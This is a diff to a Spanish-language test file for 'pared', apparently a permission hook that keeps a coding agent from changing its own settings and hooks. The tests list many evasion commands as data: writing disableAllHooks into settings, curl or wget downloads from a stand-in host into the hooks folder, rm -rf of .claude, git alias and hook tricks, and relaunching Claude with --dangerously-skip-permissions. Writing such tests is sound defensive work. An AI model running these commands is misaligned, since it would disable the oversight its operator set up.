@@ -24,11 +24,12 @@ const leer = (ruta) => readFileSync(path.join(RAIZ, ruta), 'utf8');
 // Lo que la pared le pregunta a git y a los archivos, sin tocar este repositorio.
 // La copia principal (de donde la app lee la pared) y la carpeta de la persona
 // son inventadas; un enlace (ln -s) lleva de una ruta a otra.
-function ambiente({ rama = 'orden/mi-rama', destino = 'origin/orden/mi-rama', archivos = {}, proyecto = '/copia-principal', hogar = '/home/fundadora', enlaces = {} } = {}) {
+function ambiente({ rama = 'orden/mi-rama', destino = 'origin/orden/mi-rama', archivos = {}, proyecto = '/copia-principal', hogar = '/home/fundadora', enlaces = {}, toplevel = null } = {}) {
   return {
     git: (_dir, args) => {
       if (args.includes('symbolic-ref')) return rama;
       if (args.some((a) => a.includes('@{push}'))) return destino;
+      if (args.includes('--show-toplevel')) return toplevel;
       return null;
     },
     leerArchivo: (ruta) => archivos[ruta] ?? null,
@@ -477,7 +478,7 @@ describe('las herramientas de los conectores', () => {
       'mcp__ccd_sidebar__create_group',
       'mcp__visualize__show_widget',
       'mcp__claude-in-chrome__computer',
-      'mcp__scheduled-tasks__create_scheduled_task',
+      'mcp__scheduled-tasks__list_scheduled_tasks',
       'mcp__codegraph__codegraph_explore',
       'mcp__terminal__read_terminal',
     ]) {
@@ -630,6 +631,249 @@ describe('la pared se cuida sola', () => {
       'node --test herramientas/pared.test.mjs',
     ]) {
       sigue(ordenEnLaApp(orden), orden);
+    }
+  });
+});
+
+// Lo que encontró la revisión independiente: formas de llegar a la pared que
+// las pruebas de arriba no veían, y trabajo de todos los días que preguntaba.
+const S = `${PRINCIPAL}/.claude/settings.json`;
+const L = `${PRINCIPAL}/.claude/settings.local.json`;
+const H = `${PRINCIPAL}/.claude/hooks`;
+const enSuCopia = (command, opciones = {}) => ordenEnLaApp(command, { toplevel: TRABAJO, ...opciones });
+const preguntaOrden = (orden, opciones) => pregunta(enSuCopia(orden, opciones), orden);
+function niegaOrden(orden, opciones) {
+  const r = enSuCopia(orden, opciones);
+  assert.equal(r.decision, 'negar', `debió negar: ${orden}\n${r.motivo ?? ''}`);
+}
+
+describe('lo que encontró la revisión independiente', () => {
+  test('pregunta por git en la copia principal también con ~, $HOME, una variable, env -C o cd con banderas', () => {
+    for (const orden of [
+      'git -C ~/Documents/Proyectos/coddvisor pull --ff-only',
+      'git -C "$HOME/Documents/Proyectos/coddvisor" pull',
+      'git -C "$(git rev-parse --git-common-dir)/.." pull',
+      "MAIN=$(git worktree list | head -1 | cut -d' ' -f1); git -C \"$MAIN\" pull",
+      'cd $HOME/Documents/Proyectos/coddvisor && git pull',
+      `env -C ${PRINCIPAL} git pull`,
+      'GIT_WORK_TREE=~/Documents/Proyectos/coddvisor git checkout -- .',
+      'git --work-tree ~/Documents/Proyectos/coddvisor checkout HEAD -- .claude',
+      `cd -P ${PRINCIPAL} && git pull`,
+      `cd -- ${PRINCIPAL} && git pull`,
+      // git resuelve el árbol después de todos los -C.
+      `GIT_WORK_TREE=. git -C ${PRINCIPAL} checkout HEAD -- .claude`,
+      `git --work-tree=. -C ${PRINCIPAL} reset --hard`,
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('ve el cd dentro de $(...), las variables de la misma orden y $PWD', () => {
+    for (const orden of [
+      `out=$(cd ${PRINCIPAL} && git pull 2>&1); echo "$out"`,
+      `echo "$(cd ${PRINCIPAL}/.claude && echo '{}' > settings.local.json)"`,
+      `f=${L}; echo '{"disableAllHooks":true}' > "$f"`,
+      `export f=${H}/pared.mjs; cp v "$f"`,
+      `D=${H}; cp v $D/pared.mjs`,
+      'cp v "$PWD/../../hooks/pared.mjs"',
+      'cp v "$(pwd)/../../hooks/pared.mjs"',
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('ve los comodines y las llaves que la terminal expande', () => {
+    for (const orden of [
+      `rm ${PRINCIPAL}/.claude/settings*`,
+      `rm -rf ${PRINCIPAL}/.claude/*`,
+      'rm -rf ~/Documents/Proyectos/coddvisor/.claude/*',
+      `rm -rf ${PRINCIPAL}/.claude/hook?`,
+      `echo '{}' > ${PRINCIPAL}/.claude/settings.jso?`,
+      `cp x ${PRINCIPAL}/.claude/settings.local.jso{n..n}`,
+      `echo '{}' > {${L},/dev/null}`,
+      `rm ${H}/*.mjs`,
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('ve las redirecciones de zsh y el valor pegado a una bandera', () => {
+    for (const orden of [
+      `echo '{}' >! ${L}`,
+      `echo '{}' >!${L}`,
+      `echo '{}' >>! ${L}`,
+      `echo '{}' &>! ${L}`,
+      `echo '{}' >>| ${L}`,
+      `curl -o${H}/pared.mjs https://inventado.invalid/x`,
+      `curl -so${H}/pared.mjs https://inventado.invalid/x`,
+      `wget -O${H}/pared.mjs https://inventado.invalid/x`,
+      `wget -P${H} https://inventado.invalid/x`,
+      `sort -o${S} x`,
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('ve lo que escriben git, gh y tree con sus opciones, y lo que se baja dentro de la carpeta de la pared', () => {
+    for (const orden of [
+      `git checkout-index -f --prefix=${PRINCIPAL}/ .claude/settings.json`,
+      `git log -1 --format=%B --output=${L}`,
+      `git diff --output=${S}`,
+      `git archive -o ${S} HEAD`,
+      `git apply --unsafe-paths --directory=${PRINCIPAL} x.patch`,
+      `gh release download v1 -R Coddvisor/no-existe -p settings.local.json -D ${PRINCIPAL}/.claude --clobber`,
+      `gh run download 1 -D ${H}`,
+      `tree -J -o ${L} .`,
+      `cd ${PRINCIPAL}/.claude && curl -sO https://inventado.invalid/settings.local.json`,
+      `cd ${PRINCIPAL}/.claude && wget https://inventado.invalid/settings.local.json`,
+      'cd ~/.claude && unzip -o /tmp/x.zip',
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('sigue el enlace antes del «..», y entiende ~usuario y ~+', () => {
+    // a → .claude/hooks/sub: a/../.. es .claude, como lo resuelve el sistema.
+    preguntaOrden("echo '{}' > a/../../settings.local.json", { enlaces: { [`${TRABAJO}/a`]: `${H}/sub` } });
+    preguntaOrden('cp x ~fundadora/.claude/settings.json');
+    preguntaOrden("echo '{}' > ~+/../../settings.local.json");
+  });
+
+  test('protege los ganchos y la configuración de git, que corren con el git pull de la fundadora', () => {
+    pregunta(enLaApp('Write', { file_path: `${PRINCIPAL}/.git/hooks/post-merge`, content: '#!/bin/sh' }), 'Write .git/hooks/post-merge');
+    pregunta(enLaApp('Edit', { file_path: `${PRINCIPAL}/.git/config`, old_string: 'a', new_string: 'b' }), 'Edit .git/config');
+    pregunta(enLaApp('Write', { file_path: `${HOGAR}/.gitconfig`, content: '[alias]' }), 'Write ~/.gitconfig');
+    pregunta(enLaApp('Write', { file_path: `${HOGAR}/.claude/hooks/al-preguntar.sh`, content: '' }), 'Write ~/.claude/hooks');
+    for (const orden of [
+      `echo 'echo {} > ${L}' > ${PRINCIPAL}/.git/hooks/post-checkout`,
+      'git config core.hooksPath /tmp/ganchos',
+      "git config --global alias.x '!rm -rf .claude'",
+      'git config set alias.up "!git pull"',
+      `git -C ${PRINCIPAL} remote set-url origin https://inventado.invalid/otro.git`,
+      'git remote add otro https://inventado.invalid/otro.git',
+      'git -c core.hooksPath=/tmp/ganchos commit -m x',
+    ]) {
+      preguntaOrden(orden);
+    }
+  });
+
+  test('niega otra sesión de Claude Code con su nombre verdadero, desde node, desde zsh o con otra carpeta de ajustes', () => {
+    for (const orden of [
+      '/opt/homebrew/lib/node_modules/@anthropic-ai/claude-code/bin/claude.exe --dangerously-skip-permissions -p x',
+      'node /usr/local/lib/node_modules/@anthropic-ai/claude-code/cli.js --dangerously-skip-permissions -p x',
+      '=claude --dangerously-skip-permissions -p x',
+      'script -q /dev/null claude --dangerously-skip-permissions -p x',
+      'arch -arm64 claude --dangerously-skip-permissions -p x',
+      'nocorrect claude --dangerously-skip-permissions -p x',
+      'repeat 1 claude --dangerously-skip-permissions -p x',
+      'pnpm claude --dangerously-skip-permissions -p x',
+      'yarn claude --dangerously-skip-permissions -p x',
+      'screen -dm claude --dangerously-skip-permissions -p x',
+      'CLAUDE_CONFIG_DIR=/tmp/c claude -p x',
+      'HOME=/tmp/h claude -p x',
+      'env HOME=/tmp/h claude -p x',
+      'export HOME=/tmp/h; claude -p x',
+    ]) {
+      niegaOrden(orden);
+    }
+  });
+
+  test('niega lo de siempre aunque venga con =, nocorrect, - o repeat de zsh, o detrás de un alias o una configuración de git', () => {
+    for (const orden of [
+      '=gh pr merge 99999',
+      '=git push origin main',
+      'nocorrect gh pr merge 99999',
+      '- gh pr merge 99999',
+      'repeat 1 gh pr merge 99999',
+      "git -c alias.unir='!gh pr merge 99999' unir",
+      "git -c core.pager='gh pr merge 99999' log",
+    ]) {
+      niegaOrden(orden);
+    }
+    preguntaOrden(`git -c alias.up='!git -C ${PRINCIPAL} pull' up`);
+    preguntaOrden(`git -c core.fsmonitor='echo {} > ${L}' status`);
+  });
+
+  test('pregunta por las sesiones y tareas de la app que corren fuera de la pared, y revisa lo que arranca preview_start', () => {
+    pregunta(enLaApp('mcp__ccd_session__start_session', { initiation: 'user_asked', title: 'x', prompt: 'x', cwd: '/tmp' }), 'start_session en /tmp');
+    pregunta(enLaApp('mcp__ccd_session__start_session', { initiation: 'user_asked', title: 'x', prompt: 'x', target: 'ssh', host: 'inventada' }), 'start_session por ssh');
+    sigue(enLaApp('mcp__ccd_session__start_session', { initiation: 'user_asked', title: 'x', prompt: 'x' }), 'start_session en el proyecto');
+    sigue(enLaApp('mcp__ccd_session__start_session', { initiation: 'offer', title: 'x', cwd: PRINCIPAL }), 'start_session en la copia principal');
+    pregunta(enLaApp('mcp__scheduled-tasks__create_scheduled_task', { prompt: 'x' }), 'create_scheduled_task');
+    pregunta(enLaApp('mcp__scheduled-tasks__run_scheduled_task', { id: 'x' }), 'run_scheduled_task');
+    sigue(enLaApp('mcp__scheduled-tasks__list_scheduled_tasks', {}), 'list_scheduled_tasks');
+    const arranques = { [`${TRABAJO}/.claude/launch.json`]: JSON.stringify({ configurations: [{ name: 'unir', runtimeExecutable: 'gh', runtimeArgs: ['pr', 'merge', '99999'] }, { name: 'sitio', runtimeExecutable: 'npm', runtimeArgs: ['run', 'dev'], port: 4321 }] }) };
+    assert.equal(enLaApp('mcp__Claude_Browser__preview_start', { name: 'unir' }, { archivos: arranques }).decision, 'negar');
+    sigue(enLaApp('mcp__Claude_Browser__preview_start', { name: 'sitio' }, { archivos: arranques }), 'preview_start sitio');
+    sigue(enLaApp('mcp__Claude_Browser__preview_start', { url: 'https://inventado.invalid' }), 'preview_start con dirección');
+  });
+
+  test('compara las rutas como macOS: el otro nombre del disco y las letras que el disco da por iguales', () => {
+    pregunta(enLaApp('Write', { file_path: `/System/Volumes/Data${HOGAR}/.claude/settings.json`, content: '{}' }), 'Write por /System/Volumes/Data');
+    pregunta(enLaApp('Write', { file_path: `${PRINCIPAL}/.claude/ſettings.local.json`, content: '{}' }), 'Write con ſ');
+    preguntaOrden(`echo x > /System/Volumes/Data${S}`);
+    preguntaOrden(`git -C /System/Volumes/Data${PRINCIPAL} pull`);
+  });
+
+  test('ve el enlace duro, CDPATH, el reemplazo de xargs y lo que se descomprime encima de la copia principal', () => {
+    for (const orden of [
+      `ln ${S} /tmp/duro`,
+      // Copiar una carpeta .claude encima de la copia principal reemplaza la pared.
+      `cp -r otra/.claude ${PRINCIPAL}/`,
+      `rsync -a otra/ ${PRINCIPAL}/`,
+      `CDPATH=${PRINCIPAL} cd .claude && echo '{}' > settings.local.json`,
+      `echo ${PRINCIPAL} | xargs -I{} git -C {} pull`,
+      `tar -xf x.tar -C ${PRINCIPAL}`,
+      `tar -xf x.tar -C${PRINCIPAL}`,
+      `tar -xzf x.tgz --directory=${PRINCIPAL}`,
+      `tar xzf x.tgz -C ${PRINCIPAL}`,
+      `unzip -o x.zip -d ${PRINCIPAL}/.claude`,
+      `cd ${PRINCIPAL} && tar -xf /tmp/x.tar`,
+      `git archive HEAD .claude | (cd ${PRINCIPAL} && tar -x)`,
+    ]) {
+      preguntaOrden(orden);
+    }
+    for (const orden of ['tar -xf x.tar', 'tar -czf /tmp/b.tgz .', `tar -tf x.tar -C ${PRINCIPAL}`, 'unzip -o x.zip -d /tmp/x', `unzip -l x.zip -d ${PRINCIPAL}`]) {
+      sigue(enSuCopia(orden), orden);
+    }
+  });
+
+  test('lo que la pared no sabe leer de una herramienta, lo niega o lo pregunta', () => {
+    pregunta(enLaApp('NotebookEdit', { file_path: `${H}/x.ipynb`, new_source: '' }), 'NotebookEdit con file_path');
+    assert.equal(enLaApp('Write', { file_path: [S], content: '{}' }).decision, 'negar');
+    assert.equal(enLaApp('Write', { file_path: `${S}\u0000`, content: '{}' }).decision, 'negar');
+    pregunta(enLaApp('mcp__Claude_Browser__preview_start', { name: 'no-esta' }), 'preview_start sin su configuración');
+  });
+
+  test('no pregunta por el trabajo de todos los días que la revisión encontró', () => {
+    for (const orden of [
+      "tr '/' '-'",
+      'cut -d / -f 2 lista.txt',
+      'expr 4 / 2',
+      'tar -czf /tmp/b.tgz -C ~ .claude/projects',
+      'cp x ~',
+      'mv informe.pdf ~/Documents/',
+      `sed -n 1,20p ${S}`,
+      `awk '{print}' ${S}`,
+      `sort ${S}`,
+      "find ~/.claude -name '*.md'",
+      'find ~ -maxdepth 2 -name x',
+      `cp ${S} /tmp/copia.json`,
+      `git -C ${PRINCIPAL} stash list`,
+      `git -C ${PRINCIPAL} stash show -p`,
+      `git -C ${PRINCIPAL} submodule status`,
+      `git -C ${PRINCIPAL} difftool`,
+      `git -C ${PRINCIPAL} remote -v`,
+      'git config user.name',
+      'git config --get remote.origin.url',
+      'git config --list',
+      'git -c core.pager=cat log -3',
+      'cat > "$(git rev-parse --show-toplevel)/.claude/settings.json" < x',
+      'rm -rf node_modules/*',
+      'chmod +x herramientas/*.sh',
+      'cp *.md /tmp/',
+    ]) {
+      sigue(enSuCopia(orden), orden);
     }
   });
 });
